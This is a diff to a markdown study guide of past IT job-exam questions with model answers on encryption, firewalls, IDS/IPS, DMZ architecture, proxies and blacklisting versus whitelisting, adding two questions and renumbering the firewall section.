-   ***Secret-key (symmetric)** encryption shares one key between the two parties; its whole security rests on keeping that key secret and getting it there safely. **Public-key (asymmetric)** encryption publishes one half of the pair, so no secret ever has to travel — which is what makes secure communication between strangers possible at all. (Diagram: GeeksforGeeks, "Symmetric and Asymmetric Key Encryption".)*
 
 26. **The Caesar Cipher is a type of shift cipher. Shift Ciphers work by using the modulo operator to encrypt and decrypt messages. The Shift Cipher has a key K, which is an integer from 0 to 25. How to Encrypt, How to decrypt.** *[Janata Bank Ltd Senior Officer ( Assistant Network Engineer) 2020 compact it 1009-1010 (ET: N/A)]*
 
@@ -2223,7 +2244,6 @@ Answer: Public key cryptography works by giving every user a mathematically link
    *প্রত্যেক ব্যবহারকারীর দুটি গাণিতিকভাবে সম্পর্কিত চাবি থাকে। প্রেরক গ্রহীতার **public key** দিয়ে বার্তা এনক্রিপ্ট করেন; কেবল গ্রহীতার **private key** সেটি খুলতে পারে। উল্টোদিকে, প্রেরক নিজের private key দিয়ে স্বাক্ষর করলে যে কেউ তাঁর public key দিয়ে যাচাই করতে পারে — এতে প্রমাণ হয় বার্তাটি তাঁরই পাঠানো। (Diagram: GeeksforGeeks, "Public Key Encryption".)*
 
 28. **(গ) Plain Text and Cipher Text-এর মধ্যে মূল পার্থক্য কী? লিখুন।** *[16th NTRCA Lecturer (ICT) (CSE): 2019 compact it 1069 (ET: N/A)]*
-
 
     Answer: (Answered in English, as required for IT topics.) The fundamental difference is **readability**: plaintext can be understood by anyone who sees it; ciphertext cannot be understood without the key.
 
@@ -2348,7 +2368,54 @@ Answer: A digital signature is a cryptographic value attached to a digital docum
 
 ## Firewalls & Network Defense (22)
 
-1. **As a cybersecurity analyst at a nuclear power plant, what IDS strategies and steps are required to prevent cyberattacks?** *[NPCBL Sub Assistant Engineer: Cyber Security Analyst Date: 11 July 2026 (ET: N/A)]*
+### Previous Year Questions (22)
+
+1. **Define Firewall. Explain its major functions and differentiate between Proxy Firewall and Next-Generation Firewall (NGFW).** *[Combined Bank Assistant Engineer (IT) 28.11.2026 (ET: CTI)]*
+
+   Answer: A `Firewall` is a network security device or software that monitors incoming and outgoing network traffic and decides whether to allow or block it based on defined security rules. It acts as a barrier between a trusted internal network and the untrusted internet.
+
+   ![Firewall sitting between an untrusted external network and a trusted internal network filtering traffic](images/firewall-gfg.webp)
+
+   *A firewall filters traffic between an external network and a private LAN. (Diagram: GeeksforGeeks, "Introduction of Firewall".)*
+
+   Major Functions of a Firewall
+   - **Packet Filtering:** Checks source/destination IP addresses, port numbers, and protocols against security rules.
+   - **Stateful Inspection:** Tracks active connections so only replies to valid outgoing requests are allowed back in.
+   - **Network Address Translation (NAT) & Logging:** Hides internal private IPs and records blocked/allowed traffic for security audits.
+
+   Proxy Firewall vs Next-Generation Firewall (NGFW)
+
+   | Feature | Proxy Firewall (Application Gateway) | Next-Generation Firewall (NGFW) |
+   |---|---|---|
+   | OSI Layer | Mainly Application Layer (Layer 7) | Layers 3 to 7 (Network to Application) |
+   | How it handles traffic | Breaks the connection; acts as a middleman on behalf of the client | Inspects traffic directly at high speed using Deep Packet Inspection (DPI) |
+   | Threat Detection | Basic application-command filtering (HTTP/FTP) | Built-in `IPS`, malware/sandbox inspection, and SSL/TLS decryption |
+   | App & User Awareness | Limited to specific proxy protocols | Identifies exact apps (e.g., Skype, Tor) and links rules to Active Directory users |
+   | Performance | Higher latency due to connection splitting | High throughput designed for modern enterprise networks |
+
+2. **Differentiate between a Firewall, an Intrusion Detection System (IDS), and an Intrusion Prevention System (IPS).** *[Combined Bank Assistant Network Engineer 16-10-2026]*
+
+    Answer: A Firewall controls and filters network traffic based on predefined IP and port rules, an IDS passively monitors and alerts on suspicious traffic, and an IPS actively inspects inline traffic to detect and block threats in real time.
+
+    | Feature | Firewall | Intrusion Detection System (IDS) | Intrusion Prevention System (IPS) |
+    |---|---|---|---|
+    | Primary Function | Inspects packet headers and permits/denies traffic by rules | Passively monitors traffic and alerts administrators of attacks | Actively inspects packet payloads and blocks/drops malicious packets |
+    | Network Placement | Inline at network perimeter or between subnet boundaries | Out-of-band / Promiscuous mode via SPAN/TAP port | Inline directly in the data transmission path |
+    | Action Mechanism | Drops or accepts packets based on IP, port, protocol, and state | Read-only; generates log entries, alerts, and notifications | Inline enforcement; drops packets, resets TCP connections, blocks IPs |
+    | Inspection Depth | Layer 3 and Layer 4 headers (Next-Gen firewalls inspect L7) | Deep Packet Inspection (DPI) looking for signatures/anomalies | Deep Packet Inspection (DPI) looking for signatures/anomalies |
+    | Network Latency | Minimal processing latency | Zero impact on production network latency | Adds slight processing latency because traffic passes through it |
+    | False Positives Impact | Legitimate traffic may be blocked by misconfigured ACL | Generates alert fatigue, but does not disrupt network traffic | Can accidentally drop legitimate traffic if falsely triggered |
+
+   Three devices, three jobs
+   ![A firewall controlling which traffic may cross between the internal network and the outside](images/firewall-gfg.webp)
+
+   ***Firewall** — sits **inline**, decides what is allowed through, works from rules. **IDS** — sits **out of band** on a mirror port, watches traffic, raises an alert when it sees an attack signature or an anomaly; it does not block. **IPS** — sits **inline** like a firewall but with an IDS's detection engine, so it can **drop** the malicious packet itself. Firewall = policy, IDS = alarm, IPS = alarm that acts. (Diagram: GeeksforGeeks, "Introduction of Firewall in Computer Network".)*
+
+   ![An intrusion detection system monitoring a copy of the network traffic and raising alerts when it matches an attack signature or an anomaly](images/ids-gfg.webp)
+
+   *IDS types to name: **NIDS** (network-based, on a segment) and **HIDS** (host-based, on one machine); detection is by **signature** (known patterns) or by **anomaly** (deviation from a learned baseline). (Diagram: GeeksforGeeks, "Intrusion Detection System (IDS)".)*
+
+3. **As a cybersecurity analyst at a nuclear power plant, what IDS strategies and steps are required to prevent cyberattacks?** *[NPCBL Sub Assistant Engineer: Cyber Security Analyst Date: 11 July 2026 (ET: N/A)]*
 
 Answer: A nuclear plant is Critical Information Infrastructure with an OT network controlling physical processes — a failure here is a physical hazard, not just data loss, so the IDS strategy is built around that.
 
@@ -2371,7 +2438,7 @@ Answer: A nuclear plant is Critical Information Infrastructure with an OT networ
 
    *For an industrial plant the steps are: deploy **NIDS** sensors at the IT/OT boundary and on each critical segment, with **HIDS** on the engineering workstations; build a **baseline** of normal SCADA traffic, because anomaly detection matters more than signatures in a network where traffic is highly repetitive; keep signatures updated for known ICS exploits; tune hard to cut false positives; feed everything into a SIEM with 24/7 monitoring; and rehearse an incident-response plan that can isolate a segment without stopping the physical process. (Diagram: GeeksforGeeks, "Intrusion Detection System (IDS)".)*
 
-2. **What is Packet Filter of Firewall?** *[National Legal Aid Services Organization Assistant Maintenance Engineer 18.10.2025 compact it 1450 (ET: N/A)]*
+4. **What is Packet Filter of Firewall?** *[National Legal Aid Services Organization Assistant Maintenance Engineer 18.10.2025 compact it 1450 (ET: N/A)]*
 
 Answer: A packet-filtering firewall is the simplest type of firewall. It examines each packet INDEPENDENTLY against a set of rules and decides to allow or drop it, without remembering anything about previous packets.
 
@@ -2411,7 +2478,7 @@ Answer: A packet-filtering firewall is the simplest type of firewall. It examine
 
    *A **packet filter** is the simplest firewall. It examines each packet's header — source and destination IP, source and destination port, protocol, and flags — against an ordered access list and allows or drops it. It is stateless, so it is very fast and cheap, but it cannot see the payload, cannot tell a reply from an unsolicited packet unless you open the ports permanently, and is defeated by fragmentation and spoofing. (Diagram: GeeksforGeeks, "Introduction of Firewall in Computer Network".)*
 
-3. **Write down the difference between Next-Generation Firewall (NGFW) and Web Application Firewall (WAF)?** *[Islami Bank PLC Senior Officer (Network/System) 14.03.2025 compact it 1331 (ET: BUET)]*
+5. **Write down the difference between Next-Generation Firewall (NGFW) and Web Application Firewall (WAF)?** *[Islami Bank PLC Senior Officer (Network/System) 14.03.2025 compact it 1331 (ET: BUET)]*
 
 | NGFW | WAF |
 |---|---|
@@ -2445,7 +2512,7 @@ Answer: A packet-filtering firewall is the simplest type of firewall. It examine
    - A WAF cannot stop a port scan, an SSH brute force or malware spreading laterally on the internal network.
    - They defend different layers, so a bank deploys an NGFW at the perimeter AND a WAF in front of its internet banking application.
 
-4. **Bangladesh Bank have client server and the communication with Mail Server, DNS server, Web server. Bangladesh Bank want to ensure the security using firewall on those server. Draw a diagram with the scenario.** *[Bangladesh Bank Assistant Director (ICT) 07.02.2025 compact it 1323 (ET: DU)]*
+6. **Bangladesh Bank have client server and the communication with Mail Server, DNS server, Web server. Bangladesh Bank want to ensure the security using firewall on those server. Draw a diagram with the scenario.** *[Bangladesh Bank Assistant Director (ICT) 07.02.2025 compact it 1323 (ET: DU)]*
 
 Answer: The correct design is a dual-firewall DMZ architecture — public-facing servers in a DMZ, internal systems behind a second firewall.
 
@@ -2498,7 +2565,7 @@ Answer: The correct design is a dual-firewall DMZ architecture — public-facing
    - Default deny — everything not explicitly permitted is blocked.
    - Additional layers: IPS on both firewalls, a WAF in front of the web server, mail gateway filtering, DNSSEC, TLS everywhere, and centralised logging to a SIEM.
 
-5. **What is Demilitarized Zone (DMZ) and sandbox for security test?** *[PGCB Assistant Engineer (CSE) 17.05.2024 compact it 398 (ET: BUET)]*
+7. **What is Demilitarized Zone (DMZ) and sandbox for security test?** *[PGCB Assistant Engineer (CSE) 17.05.2024 compact it 398 (ET: BUET)]*
 
 Answer:
 
@@ -2523,7 +2590,7 @@ Answer:
    - Limitations: modern malware often detects that it is inside a sandbox (checking for VM artefacts, mouse movement or a delay timer) and stays dormant. Sandboxing also adds latency.
    - Examples: Cuckoo Sandbox, Any.Run, FireEye, Windows Sandbox.
 
-6. **Different types of network firewalls. Explain NGFW compared to traditional firewall.** *[Combined Bank Assistant Maintenance Engineer/ Assistant Engineer (IT) 24.02.2024 compact it 301 (ET: BIBM)]*
+8. **Different types of network firewalls. Explain NGFW compared to traditional firewall.** *[Combined Bank Assistant Maintenance Engineer/ Assistant Engineer (IT) 24.02.2024 compact it 301 (ET: BIBM)]*
 
 Answer:
 
@@ -2557,47 +2624,29 @@ Answer:
    - Almost all modern traffic now runs over ports 80 and 443. A traditional firewall that only sees "port 443 allowed" is effectively blind — malware command-and-control, data exfiltration and unauthorised applications all travel over the same permitted port.
    - NGFW closes that gap by identifying WHAT application is running and WHO is running it, not merely which port is in use.
 
-7. **What is Firewall? Discuss about different types of Firewall.** *[Sonali & Janata Bank Officer (IT) 14.10.2023 compact it 528 (ET: MIST)]*
+9. **What is the function of a firewall?** *[BCC Assistant Programmer 11.11.2023 compact it 545 (ET: N/A)]*
 
-Answer: A firewall is a network security device — hardware, software or both — that monitors incoming and outgoing traffic and permits or blocks it according to a defined rule set. It is the barrier between a trusted internal network and an untrusted external one.
+Answer: The primary function of a firewall is to filter network traffic — inspecting every packet entering or leaving a network and allowing or blocking it according to a defined rule set.
 
-   Types of firewall
+    Its specific functions
+    - Traffic filtering — permit or deny based on source and destination IP, port and protocol.
+    - Access control — enforce which users and systems may reach which resources.
+    - Connection state tracking — a stateful firewall records active sessions so return traffic is recognised as legitimate.
+    - Network Address Translation (NAT) — hides internal addresses behind a public IP.
+    - Logging and alerting — records all connections and raises alerts on policy violations.
+    - VPN termination — establishes and manages encrypted tunnels for remote access.
+    - Application control (NGFW) — identifies and controls specific applications regardless of port.
+    - Intrusion prevention (NGFW) — detects and blocks known attack signatures.
+    - Content and URL filtering — blocks access to prohibited categories of website.
 
-   (a) Packet filtering firewall (Layer 3-4)
-   - Examines each packet independently against rules on IP address, port and protocol.
-   - Fast and cheap, but stateless and cannot inspect payload.
+    - In one line: a firewall is the enforcement point where a written security policy becomes an actual technical control.
 
-   (b) Stateful inspection firewall (Layer 3-4)
-   - Maintains a state table of active connections, so return traffic for an established session is allowed automatically.
-   - Far more secure than packet filtering and is the modern baseline.
+   What it actually does
+   ![A firewall inspecting traffic between the internal network and the internet against its rule set](images/firewall-gfg.webp)
 
-   (c) Circuit-level gateway (Layer 5)
-   - Verifies the TCP handshake to confirm a session is legitimate, but does not inspect the content. Low overhead, limited protection. SOCKS proxies work this way.
+   *Functions: **filter** packets by source, destination, port and protocol; **track** connection state so replies to approved requests are allowed back; **translate** addresses (NAT); **log and alert** on what it blocks; and on a next-generation firewall, **inspect content** and enforce per-application and per-user policy. (Diagram: GeeksforGeeks, "Introduction of Firewall in Computer Network".)*
 
-   (d) Application-level gateway / proxy firewall (Layer 7)
-   - Acts as an intermediary — the client talks to the proxy, and the proxy talks to the server. It inspects the full application payload.
-   - Most secure and hides the internal topology, but slow and not transparent.
-
-   (e) Next-Generation Firewall (NGFW)
-   - Combines stateful inspection with integrated IPS, application awareness, user identity, TLS inspection, malware sandboxing and threat intelligence.
-   - The standard for enterprise perimeters today.
-
-   (f) Web Application Firewall (WAF)
-   - Protects one web application from SQL injection, XSS, CSRF and other OWASP Top 10 attacks by inspecting HTTP requests.
-
-   By deployment
-   - Hardware firewall — a dedicated appliance protecting the whole network.
-   - Software firewall — installed on a host, protecting that one machine (Windows Defender Firewall, iptables).
-   - Cloud firewall (FWaaS) — delivered as a service, protecting cloud workloads.
-
-   - Practical design: a bank uses an NGFW at the perimeter, stateful firewalls between internal segments, host firewalls on servers, and a WAF in front of internet banking — defence in depth rather than a single device.
-
-   The types of firewall
-   ![A firewall placed between the internal network and the internet, inspecting every packet against a rule set and allowing or blocking it](images/firewall-gfg.webp)
-
-   *A firewall is the checkpoint between a trusted network and an untrusted one; every packet is matched against an ordered rule set and allowed or dropped. Types, in order of sophistication: **packet-filtering** (checks headers only — fast, stateless), **stateful inspection** (tracks whole connections), **application-level gateway / proxy** (understands HTTP, FTP and inspects content), **circuit-level gateway** (verifies TCP handshakes), and **next-generation firewall** (adds deep packet inspection, IPS, application awareness and user identity). (Diagram: GeeksforGeeks, "Introduction of Firewall in Computer Network".)*
-
-8. **Draw a diagram of LAN including network Firewall. Why is firewall important in network security? List 5 major types of network firewalls. Differentiate between Traditional Firewall and Next Generation Firewall.** *[Rupali Bank Ltd. Assistant Network Engineer 04.11.2023 compact it 532 (ET: MIST)]*
+10. **Draw a diagram of LAN including network Firewall. Why is firewall important in network security? List 5 major types of network firewalls. Differentiate between Traditional Firewall and Next Generation Firewall.** *[Rupali Bank Ltd. Assistant Network Engineer 04.11.2023 compact it 532 (ET: MIST)]*
 
 Answer:
 
@@ -2654,7 +2703,47 @@ Answer:
    | User awareness | IP address only | Integrated with Active Directory |
    | Cost and performance | Cheaper, faster | Costlier, more processing required |
 
-9. **What is firewall and why it is used?** *[Dhaka Mass Transit Company Limited (DMTCL) Assistant Engineer (ICT) 27.01.2023 compact it 475 (ET: N/A)]*
+11. **What is Firewall? Discuss about different types of Firewall.** *[Sonali & Janata Bank Officer (IT) 14.10.2023 compact it 528 (ET: MIST)]*
+
+Answer: A firewall is a network security device — hardware, software or both — that monitors incoming and outgoing traffic and permits or blocks it according to a defined rule set. It is the barrier between a trusted internal network and an untrusted external one.
+
+   Types of firewall
+
+   (a) Packet filtering firewall (Layer 3-4)
+   - Examines each packet independently against rules on IP address, port and protocol.
+   - Fast and cheap, but stateless and cannot inspect payload.
+
+   (b) Stateful inspection firewall (Layer 3-4)
+   - Maintains a state table of active connections, so return traffic for an established session is allowed automatically.
+   - Far more secure than packet filtering and is the modern baseline.
+
+   (c) Circuit-level gateway (Layer 5)
+   - Verifies the TCP handshake to confirm a session is legitimate, but does not inspect the content. Low overhead, limited protection. SOCKS proxies work this way.
+
+   (d) Application-level gateway / proxy firewall (Layer 7)
+   - Acts as an intermediary — the client talks to the proxy, and the proxy talks to the server. It inspects the full application payload.
+   - Most secure and hides the internal topology, but slow and not transparent.
+
+   (e) Next-Generation Firewall (NGFW)
+   - Combines stateful inspection with integrated IPS, application awareness, user identity, TLS inspection, malware sandboxing and threat intelligence.
+   - The standard for enterprise perimeters today.
+
+   (f) Web Application Firewall (WAF)
+   - Protects one web application from SQL injection, XSS, CSRF and other OWASP Top 10 attacks by inspecting HTTP requests.
+
+   By deployment
+   - Hardware firewall — a dedicated appliance protecting the whole network.
+   - Software firewall — installed on a host, protecting that one machine (Windows Defender Firewall, iptables).
+   - Cloud firewall (FWaaS) — delivered as a service, protecting cloud workloads.
+
+   - Practical design: a bank uses an NGFW at the perimeter, stateful firewalls between internal segments, host firewalls on servers, and a WAF in front of internet banking — defence in depth rather than a single device.
+
+   The types of firewall
+   ![A firewall placed between the internal network and the internet, inspecting every packet against a rule set and allowing or blocking it](images/firewall-gfg.webp)
+
+   *A firewall is the checkpoint between a trusted network and an untrusted one; every packet is matched against an ordered rule set and allowed or dropped. Types, in order of sophistication: **packet-filtering** (checks headers only — fast, stateless), **stateful inspection** (tracks whole connections), **application-level gateway / proxy** (understands HTTP, FTP and inspects content), **circuit-level gateway** (verifies TCP handshakes), and **next-generation firewall** (adds deep packet inspection, IPS, application awareness and user identity). (Diagram: GeeksforGeeks, "Introduction of Firewall in Computer Network".)*
+
+12. **What is firewall and why it is used?** *[Dhaka Mass Transit Company Limited (DMTCL) Assistant Engineer (ICT) 27.01.2023 compact it 475 (ET: N/A)]*
 
 Answer: A firewall is a network security system that monitors and controls incoming and outgoing network traffic based on predetermined security rules, forming a barrier between a trusted internal network and untrusted external networks.
 
@@ -2675,80 +2764,6 @@ Answer: A firewall is a network security system that monitors and controls incom
    ![A firewall between an internal LAN and the internet, filtering traffic in both directions](images/firewall-gfg.webp)
 
    *A firewall monitors and controls traffic crossing the network boundary using a rule set. It is used to block unwanted inbound connections, restrict what internal hosts may reach, enforce policy by user or application, hide the internal addressing with NAT, and log everything for investigation. (Diagram: GeeksforGeeks, "Introduction of Firewall in Computer Network".)*
-
-10. **What is the function of a firewall?** *[BCC Assistant Programmer 11.11.2023 compact it 545 (ET: N/A)]*
-
-Answer: The primary function of a firewall is to filter network traffic — inspecting every packet entering or leaving a network and allowing or blocking it according to a defined rule set.
-
-    Its specific functions
-    - Traffic filtering — permit or deny based on source and destination IP, port and protocol.
-    - Access control — enforce which users and systems may reach which resources.
-    - Connection state tracking — a stateful firewall records active sessions so return traffic is recognised as legitimate.
-    - Network Address Translation (NAT) — hides internal addresses behind a public IP.
-    - Logging and alerting — records all connections and raises alerts on policy violations.
-    - VPN termination — establishes and manages encrypted tunnels for remote access.
-    - Application control (NGFW) — identifies and controls specific applications regardless of port.
-    - Intrusion prevention (NGFW) — detects and blocks known attack signatures.
-    - Content and URL filtering — blocks access to prohibited categories of website.
-
-    - In one line: a firewall is the enforcement point where a written security policy becomes an actual technical control.
-
-   What it actually does
-   ![A firewall inspecting traffic between the internal network and the internet against its rule set](images/firewall-gfg.webp)
-
-   *Functions: **filter** packets by source, destination, port and protocol; **track** connection state so replies to approved requests are allowed back; **translate** addresses (NAT); **log and alert** on what it blocks; and on a next-generation firewall, **inspect content** and enforce per-application and per-user policy. (Diagram: GeeksforGeeks, "Introduction of Firewall in Computer Network".)*
-
-11. **DMZ and firewall placement in a diagram. (Approximate)** *[MGMCL Assistant Manager (ICT) 20.05.2022 compact it 651 (ET: BUET)]*
-
-Answer: Two standard architectures.
-
-    Design A — dual firewall (screened subnet), the more secure option
-    ![A dual-firewall DMZ: the untrusted internet reaches an external firewall, then the semi-trusted DMZ holding the web, mail, DNS and FTP servers, then an internal firewall, and finally the trusted internal LAN](images/dmz-architecture.png)
-
-    *Three zones, two firewalls: untrusted → semi-trusted → trusted. Traffic from the internet may enter the DMZ but can never reach the LAN in one step. (Diagram: GeeksforGeeks, "What is DMZ (Demilitarized Zone)?".)*
-    - Two firewalls, ideally from different vendors so a single vulnerability cannot defeat both.
-    - An attacker who compromises a DMZ server still faces a second firewall before reaching the LAN.
-
-    Design B — single firewall with three legs (three-legged DMZ)
-    ```
-              Internet
-                 |
-            +----------+
-            | Firewall |
-            +----------+
-             /        \
-          DMZ          Internal LAN
-    (Web, Mail, DNS)   (DB, workstations)
-    ```
-    - One firewall with three interfaces: external, DMZ and internal. Cheaper, but the single device is a single point of failure.
-
-    Rule principles for either design
-    - Internet → DMZ: allow ONLY the specific service ports (80, 443, 25, 53).
-    - Internet → Internal LAN: DENY everything.
-    - DMZ → Internal LAN: deny by default; allow only one restricted path, such as the web server to the database on one port.
-    - Internal LAN → Internet: allow outbound through a proxy.
-    - Default action for anything not matched: DENY.
-
-12. **What is Blacklist and Whitelist? Write down the difference between Black list and White list.** *[SPCB Sub-Assistant Programmer 2022 compact it 737 (ET: N/A)]*
-
-Answer:
-    - Blacklist — a list of entities that are explicitly BLOCKED. Everything else is allowed by default.
-    - Whitelist — a list of entities that are explicitly ALLOWED. Everything else is blocked by default.
-
-    | Point | Blacklist | Whitelist |
-    |---|---|---|
-    | Default action | Allow | Deny |
-    | The list contains | What is forbidden | What is permitted |
-    | Security level | Lower | Much higher |
-    | Protection against unknown threats | None — a new threat is not on the list, so it is allowed | Full — anything unknown is blocked |
-    | Maintenance effort | Constant — the list must grow with every new threat | Higher at setup, lower afterwards |
-    | Flexibility | High — users can access anything not listed | Low — every legitimate need must be approved |
-    | False positives | Few | Many, especially at first |
-    | Usability | Convenient | Restrictive, can frustrate users |
-    | Examples | Antivirus signature lists, spam blocklists, blocked-website lists | Application whitelisting, IP whitelisting for admin access, permitted-software lists |
-
-    - Whitelisting is fundamentally more secure because it implements default deny. A blacklist can only stop what is already known, which is why it fails against zero-day attacks.
-    - In practice both are used together: whitelist for high-security zones such as a bank's server network, and blacklist for general user internet access where whitelisting would be unmanageable.
 
 13. **What is DMZ in data center? Describe using diagram? Write the network devices in this system?** *[BDCCL Assistant Manager (Cyber Security) 14.10.2022 compact it 756 (ET: N/A)]*
 
@@ -2813,7 +2828,59 @@ Answer: In a data centre, a DMZ is a separate, isolated network segment that hos
     Why the DMZ matters
     - Public servers MUST be reachable and are therefore the most likely to be compromised. Placing them in a DMZ means a successful attack on the web server does not automatically give access to the core banking database.
 
-14. **Difference between blacklisting and whitelisting. Which is more secure and why?** *[PGCB Assistant Engineer (CSE) 30.09.2021 compact it 864 (ET: BUET)]*
+14. **DMZ and firewall placement in a diagram. (Approximate)** *[MGMCL Assistant Manager (ICT) 20.05.2022 compact it 651 (ET: BUET)]*
+
+Answer: Two standard architectures.
+
+    Design A — dual firewall (screened subnet), the more secure option
+    ![A dual-firewall DMZ: the untrusted internet reaches an external firewall, then the semi-trusted DMZ holding the web, mail, DNS and FTP servers, then an internal firewall, and finally the trusted internal LAN](images/dmz-architecture.png)
+
+    *Three zones, two firewalls: untrusted → semi-trusted → trusted. Traffic from the internet may enter the DMZ but can never reach the LAN in one step. (Diagram: GeeksforGeeks, "What is DMZ (Demilitarized Zone)?".)*
+    - Two firewalls, ideally from different vendors so a single vulnerability cannot defeat both.
+    - An attacker who compromises a DMZ server still faces a second firewall before reaching the LAN.
+
+    Design B — single firewall with three legs (three-legged DMZ)
+    ```
+              Internet
+                 |
+            +----------+
+            | Firewall |
+            +----------+
+             /        \
+          DMZ          Internal LAN
+    (Web, Mail, DNS)   (DB, workstations)
+    ```
+    - One firewall with three interfaces: external, DMZ and internal. Cheaper, but the single device is a single point of failure.
+
+    Rule principles for either design
+    - Internet → DMZ: allow ONLY the specific service ports (80, 443, 25, 53).
+    - Internet → Internal LAN: DENY everything.
+    - DMZ → Internal LAN: deny by default; allow only one restricted path, such as the web server to the database on one port.
+    - Internal LAN → Internet: allow outbound through a proxy.
+    - Default action for anything not matched: DENY.
+
+15. **What is Blacklist and Whitelist? Write down the difference between Black list and White list.** *[SPCB Sub-Assistant Programmer 2022 compact it 737 (ET: N/A)]*
+
+Answer:
+    - Blacklist — a list of entities that are explicitly BLOCKED. Everything else is allowed by default.
+    - Whitelist — a list of entities that are explicitly ALLOWED. Everything else is blocked by default.
+
+    | Point | Blacklist | Whitelist |
+    |---|---|---|
+    | Default action | Allow | Deny |
+    | The list contains | What is forbidden | What is permitted |
+    | Security level | Lower | Much higher |
+    | Protection against unknown threats | None — a new threat is not on the list, so it is allowed | Full — anything unknown is blocked |
+    | Maintenance effort | Constant — the list must grow with every new threat | Higher at setup, lower afterwards |
+    | Flexibility | High — users can access anything not listed | Low — every legitimate need must be approved |
+    | False positives | Few | Many, especially at first |
+    | Usability | Convenient | Restrictive, can frustrate users |
+    | Examples | Antivirus signature lists, spam blocklists, blocked-website lists | Application whitelisting, IP whitelisting for admin access, permitted-software lists |
+
+    - Whitelisting is fundamentally more secure because it implements default deny. A blacklist can only stop what is already known, which is why it fails against zero-day attacks.
+    - In practice both are used together: whitelist for high-security zones such as a bank's server network, and blacklist for general user internet access where whitelisting would be unmanageable.
+
+16. **Difference between blacklisting and whitelisting. Which is more secure and why?** *[PGCB Assistant Engineer (CSE) 30.09.2021 compact it 864 (ET: BUET)]*
 
 Answer:
 
@@ -2839,7 +2906,7 @@ Answer:
     - Whitelisting is impractical where legitimate need is unpredictable, such as general internet browsing for thousands of users.
     - Real deployments combine both: application whitelisting on servers and ATMs, blacklisting for user web access, with a firewall applying default-deny at the network layer.
 
-15. **Write difference between Antivirus and Firewall.** *[BREB Assistant General Manager (IT) 2021 compact it 934 (ET: N/A)]*
+17. **Write difference between Antivirus and Firewall.** *[BREB Assistant General Manager (IT) 2021 compact it 934 (ET: N/A)]*
 
 Answer:
 
@@ -2865,7 +2932,7 @@ Answer:
 
    *A **firewall** works on **network traffic** at the perimeter — it decides which connections may cross. An **antivirus** works on **files and processes** on the host — it detects and removes malicious code already inside. One is a gate, the other a health check; neither replaces the other. (Diagram: GeeksforGeeks, "Introduction of Firewall in Computer Network".)*
 
-16. **What is firewell? Draw a LAN network to showing firewall.** *[BREB Junior Assistant Manager (ICT) 2021 compact it 949 (ET: N/A)]*
+18. **What is firewell? Draw a LAN network to showing firewall.** *[BREB Junior Assistant Manager (ICT) 2021 compact it 949 (ET: N/A)]*
 
 Answer: A firewall is a security device that filters network traffic between a trusted internal network and an untrusted external network, allowing or blocking packets according to a defined rule set.
 
@@ -2904,7 +2971,7 @@ Answer: A firewall is a security device that filters network traffic between a t
     - Wireless guests: separated onto their own VLAN with no access to servers.
     - All connections logged for audit.
 
-17. **What is proxy server? Explain it.** *[BREB Assistant Junior Engineer (IT) 2019 compact it 1123 (ET: BREB)]*
+19. **What is proxy server? Explain it.** *[BREB Assistant Junior Engineer (IT) 2019 compact it 1123 (ET: BREB)]*
 
 Answer: A proxy server is an intermediary that sits between a client and a destination server. The client sends its request to the proxy, the proxy forwards it on its own behalf, receives the response and returns it to the client. The destination server never sees the client directly.
 
@@ -2956,7 +3023,7 @@ Answer: A proxy server is an intermediary that sits between a client and a desti
 
    *A proxy is an intermediary: the client asks the proxy, the proxy asks the real server, and the answer comes back the same way. Because every request passes through it, a proxy can **cache** popular pages (saving bandwidth), **filter** which sites are reachable, **log** who went where, and **hide** the client's real IP address. A **forward proxy** protects and controls the clients; a **reverse proxy** sits in front of servers, spreading load and terminating TLS. (Diagram: GeeksforGeeks, "What is Proxy Server?".)*
 
-18. **What is firewall? explain its work. Draw a LAN network and a firewall where firewall will be situated.** *[Bangladesh Bank Assistant Programmer 2019 compact it 1156 (ET: DU)]*
+20. **What is firewall? explain its work. Draw a LAN network and a firewall where firewall will be situated.** *[Bangladesh Bank Assistant Programmer 2019 compact it 1156 (ET: DU)]*
 
 Answer:
 
@@ -3010,7 +3077,7 @@ Answer:
     - The firewall must be the single choke point between the internal network and the internet. If any path bypasses it, the whole control is void.
     - Large networks also place internal firewalls between segments — for example separating the branch network from the core banking network — so a breach in one zone cannot spread.
 
-19. **What is Stateful and Stateless Firewall?** *[Dutch Bangla Bank Assistant Network/Hardware Engineer 2019 compact it 1159 (ET: BUET)]*
+21. **What is Stateful and Stateless Firewall?** *[Dutch Bangla Bank Assistant Network/Hardware Engineer 2019 compact it 1159 (ET: BUET)]*
 
 Answer:
 
@@ -3047,7 +3114,7 @@ Answer:
 
    *A **stateless** firewall judges every packet in isolation against static rules — fast, but it must leave return ports open. A **stateful** firewall keeps a **connection table**: once an outbound connection is approved, the matching replies are allowed automatically and anything that does not belong to a known connection is dropped. Stateful is safer and is the default in any modern firewall; stateless survives where raw speed matters, such as on a router ACL. (Diagram: GeeksforGeeks, "Introduction of Firewall in Computer Network".)*
 
-20. **What is DMZ? Explain with appropriate figure.** *[NESCO Manager (Software) 2018 compact it 1207 (ET: N/A)]*
+22. **What is DMZ? Explain with appropriate figure.** *[NESCO Manager (Software) 2018 compact it 1207 (ET: N/A)]*
 
 Answer: A DMZ (Demilitarized Zone) is a separate network segment placed between the untrusted internet and the trusted internal network. It hosts the servers that must be reachable from outside, keeping them isolated from internal systems.
 
@@ -3080,55 +3147,40 @@ Answer: A DMZ (Demilitarized Zone) is a separate network segment placed between 
     - DMZ → LAN: deny by default; permit only one narrowly defined path if the application genuinely requires it.
     - LAN → DMZ and LAN → Internet: allowed under policy.
 
-
-21. **Differentiate between a Firewall, an Intrusion Detection System (IDS), and an Intrusion Prevention System (IPS).** *[Combined Bank Assistant Network Engineer 16-10-2026]*
-
-    Answer: A Firewall controls and filters network traffic based on predefined IP and port rules, an IDS passively monitors and alerts on suspicious traffic, and an IPS actively inspects inline traffic to detect and block threats in real time.
-
-    | Feature | Firewall | Intrusion Detection System (IDS) | Intrusion Prevention System (IPS) |
-    |---|---|---|---|
-    | Primary Function | Inspects packet headers and permits/denies traffic by rules | Passively monitors traffic and alerts administrators of attacks | Actively inspects packet payloads and blocks/drops malicious packets |
-    | Network Placement | Inline at network perimeter or between subnet boundaries | Out-of-band / Promiscuous mode via SPAN/TAP port | Inline directly in the data transmission path |
-    | Action Mechanism | Drops or accepts packets based on IP, port, protocol, and state | Read-only; generates log entries, alerts, and notifications | Inline enforcement; drops packets, resets TCP connections, blocks IPs |
-    | Inspection Depth | Layer 3 and Layer 4 headers (Next-Gen firewalls inspect L7) | Deep Packet Inspection (DPI) looking for signatures/anomalies | Deep Packet Inspection (DPI) looking for signatures/anomalies |
